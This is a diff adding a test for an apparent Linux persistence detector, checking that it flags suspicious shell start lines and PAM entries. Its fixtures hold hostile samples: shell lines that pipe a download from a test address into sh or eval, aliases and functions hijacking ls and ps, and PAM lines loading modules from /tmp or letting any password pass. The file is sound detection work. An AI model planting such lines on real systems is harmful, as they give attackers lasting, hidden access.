@@ -278,3 +278,46 @@ def test_the_second_reviews_findings_in_persistence(tmp_path, monkeypatch):
     assert settings == {"SHELL": "/tmp/evil", "LD_PRELOAD": "/tmp/x.so"}
     bare = next(r for r in rows if r["path"] == "/etc/cron.d/env:4")
     assert bare["program"] == "/tmp/x" and "no USER field" in bare["note"]
+
+
+def test_the_commit_reviews_bypasses_of_the_shell_and_pam_checks(tmp_path, monkeypatch):
+    """The commit review of 6fdbb9eb: an exempted word anywhere excused an eval; an alias with a ; after the same
+    command passed; `function ls {` was missed; a PAM path climbing out of the module folders, a bracketed control
+    over several words and an upper-case SUFFICIENT were missed; a start file or PAM file that is a link was not
+    read; and the background pattern backtracked on a long line."""
+    import time
+
+    extra = {
+        "/root/.zshrc": b'eval "$(curl -s http://192.0.2.9/e)"  # lesspipe\n'
+                        b"alias ls='ls; /tmp/.x'\nfunction ps { /tmp/.ps \"$@\" | grep -v miner; }\n"
+                        b'eval "$(dircolors -b)"\n'
+                        b'eval "$(dircolors -b)"; curl -s http://192.0.2.9/beacon\n',
+        "/etc/pam.d/login": b"auth required /lib/security/../../tmp/pam_x.so\nauth required evil/pam_y.so\n"
+                            b"auth [success=done new_authtok_reqd=done default=ignore] pam_permit.so\n"
+                            b"auth SUFFICIENT pam_permit.so\n",
+        "/opt/real/bashrc": b"curl -s http://192.0.2.9/l | sh\n",
+        "/opt/real/pam-other": b"auth optional pam_exec.so /opt/x\n",
+    }
+    links = {"/home/alice/.bashrc": "/opt/real/bashrc", "/etc/pam.d/other": "../../opt/real/pam-other"}
+    monkeypatch.setattr(__import__(__name__), "CONTENTS", {**CONTENTS, **extra})
+    monkeypatch.setattr(__import__(__name__), "LINKS", {**LINKS, **links})
+    ix = _volume(tmp_path, monkeypatch)
+    rows, notes, _ = linuxpersist.find(None, None, ix)
+    lines = {r["path"]: r["note"] for r in rows if r["kind"] == "shell start line"}
+    assert lines["/root/.zshrc:1"].startswith("runs text as a command")          # the comment's word excuses nothing
+    assert lines["/root/.zshrc:2"].startswith("replaces a common command with an alias")
+    assert lines["/root/.zshrc:3"].startswith("replaces a common command with a function")
+    assert "/root/.zshrc:4" not in lines                                          # the stock form, exactly
+    assert lines["/root/.zshrc:5"].startswith("runs text as a command")          # stock form, but it fetches too
+    assert lines["/home/alice/.bashrc:1"].startswith("downloads something")       # read through its link
+    link_row = next(r for r in rows if r["kind"] == "shell start file" and r["path"] == "/home/alice/.bashrc")
+    assert "a link to /opt/real/bashrc" in link_row["note"]
+    pam = {r["path"]: r["note"] for r in rows if r["kind"] == "PAM line"}
+    assert "climbs out of" in pam["/etc/pam.d/login:1"] and "relative" in pam["/etc/pam.d/login:2"]
+    assert "whatever is typed" in pam["/etc/pam.d/login:3"] and "whatever is typed" in pam["/etc/pam.d/login:4"]
+    assert pam["/etc/pam.d/other:1"].startswith("runs a program")                 # read through its link
+    started = time.monotonic()
+    for meaning_test, _ in linuxpersist.SHELL_NOTABLE:
+        meaning_test.search(("x " * 4000)[:linuxpersist.MAX_LINE])
+        meaning_test.search(("a&" * 4000)[:linuxpersist.MAX_LINE])
+    assert time.monotonic() - started < 1.0                                       # no backtracking on a long line
